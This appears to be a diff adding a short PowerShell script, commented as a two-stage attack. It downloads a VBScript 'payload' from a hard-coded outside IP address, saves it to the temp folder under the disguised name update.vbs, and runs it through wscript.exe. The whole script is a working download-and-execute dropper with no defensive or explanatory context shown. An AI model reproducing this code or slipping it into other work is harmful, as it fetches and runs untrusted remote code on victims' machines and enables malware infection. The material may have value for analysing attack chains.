@@ -1,0 +1,8 @@
+# Stage 1: The PowerShell script downloads the VBScript payload
+$url = "http://45.153.34.225/k.vbs"
+$path = "$env:temp\update.vbs"
+
+(New-Object Net.WebClient).DownloadFile($url, $path)
+
+# Stage 2: It launches the VBScript using the Windows Script Host
+Start-Process "wscript.exe" -ArgumentList "//nologo $path"
